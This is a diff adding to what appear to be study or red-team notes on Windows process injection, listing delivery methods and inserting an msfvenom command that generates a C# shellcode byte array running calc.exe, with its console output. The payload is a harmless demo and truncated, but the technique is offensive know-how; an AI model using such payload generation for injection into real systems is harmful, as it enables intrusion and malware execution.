@@ -29,6 +29,13 @@ This technique starts a suspended process, then overwrites the suspended process
 * rundotnetdll32
 * WMI
 # Shell Code Injection
+`msfvenom -p windows/x64/exec --format csharp CMD=calc.exe`<br>
+`No platform was selected, choosing Msf::Module::Platform::Windows from the payload`<br>
+`No Arch selected, selecting Arch: x64 from the payload`<br>
+`No encoder or badchars specified, outputting raw payload`<br>
+`Payload size: 276 bytes`<br>
+`Final size of csharp file: 1430 bytes`<br>
+`byte[] buf = new byte[276] {0xfc,0x48, ... ,0x65,0x00 };`<br>
 * PowerShell
 * rundotnetdll32
 * WMI
